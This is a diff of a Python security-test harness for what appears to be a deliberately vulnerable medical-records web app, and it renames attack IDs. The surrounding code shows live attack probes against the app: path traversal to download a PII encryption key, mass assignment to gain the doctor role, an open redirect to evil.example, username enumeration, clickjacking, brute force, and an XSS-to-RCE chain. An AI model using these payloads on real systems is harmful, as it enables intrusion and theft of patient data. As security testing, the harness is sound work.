@@ -225,7 +225,7 @@ def tc7_bruteforce(base):
     return result("EXPLOITED", f"{len(guesses)} password guesses accepted with no throttling", r.status_code)
 
 
-# --------------------------------------------------------------------------- extra attacks (A7-A11, chain)
+# --------------------------------------------------------------------------- extra attacks (A7, A8), probes (P1-P3) and the chain
 def tc10_path_traversal(base):
     """A7: climb out of exports/ and download the AES key that protects the PII columns (L4)."""
     key = db.load_key()  # make sure the asset exists, as it would on a real server
@@ -239,7 +239,7 @@ def tc10_path_traversal(base):
 
 
 def tc11_mass_assignment(base):
-    """A8: a patient adds role=doctor to the profile form and becomes a doctor."""
+    """P1: a patient adds role=doctor to the profile form and becomes a doctor."""
     s = login(base, "alice", "alice123")
     post_form(s, base + "/profile", base + "/profile", {"display_name": "Alice Walker", "role": "doctor"})
     r = s.get(base + "/search")
@@ -250,7 +250,7 @@ def tc11_mass_assignment(base):
 
 
 def tc12_open_redirect(base):
-    """A9: a phishing link to the real login page that sends the user on to evil.example afterwards."""
+    """P2: a phishing link to the real login page that sends the user on to evil.example afterwards."""
     s = requests.Session()
     tok = token_from(s.get(base + "/login", params={"next": payload("TC12")}).text)
     data = {"username": "alice", "password": "alice123", "next": payload("TC12")}
@@ -264,7 +264,7 @@ def tc12_open_redirect(base):
 
 
 def tc13_user_enumeration(base):
-    """A10: tell real usernames from fake ones by the error message or by the response time."""
+    """A8: tell real usernames from fake ones by the error message or by the response time."""
     def attempt(user):
         s = requests.Session()
         tok = token_from(s.get(base + "/login").text)
@@ -290,7 +290,7 @@ def tc13_user_enumeration(base):
 
 
 def tc14_clickjacking(base):
-    """A11: can evil.example load the record page in an invisible iframe?"""
+    """P3: can evil.example load the record page in an invisible iframe?"""
     s = login(base, "alice", "alice123")
     r = s.get(base + "/records/1")
     by = []
@@ -359,13 +359,13 @@ TESTS = [
     {"id": "TC9", "attack": "A6 Stolen password", "payload": "dr_tran / tran123 (leaked), no phone",
      "fn": tc9_stolen_password},
     {"id": "TC10", "attack": "A7 Path traversal", "payload": "../data/pii.key", "fn": tc10_path_traversal},
-    {"id": "TC11", "attack": "A8 Mass assignment", "payload": "POST /profile display_name=...&role=doctor",
+    {"id": "TC11", "attack": "P1 Mass assignment", "payload": "POST /profile display_name=...&role=doctor",
      "fn": tc11_mass_assignment},
-    {"id": "TC12", "attack": "A9 Open redirect", "payload": "https://evil.example/portal-login",
+    {"id": "TC12", "attack": "P2 Open redirect", "payload": "https://evil.example/portal-login",
      "fn": tc12_open_redirect},
-    {"id": "TC13", "attack": "A10 Username enum.", "payload": "dr_patel vs dr_nobody, wrong password",
+    {"id": "TC13", "attack": "A8 Username enum.", "payload": "dr_patel vs dr_nobody, wrong password",
      "fn": tc13_user_enumeration},
-    {"id": "TC14", "attack": "A11 Clickjacking", "payload": "<iframe src=/records/1> on evil.example",
+    {"id": "TC14", "attack": "P3 Clickjacking", "payload": "<iframe src=/records/1> on evil.example",
      "fn": tc14_clickjacking},
     {"id": "TC15", "attack": "Chain XSS>hijack>RCE", "payload": "note script -> doctor cookie -> /export",
      "fn": tc15_chain},
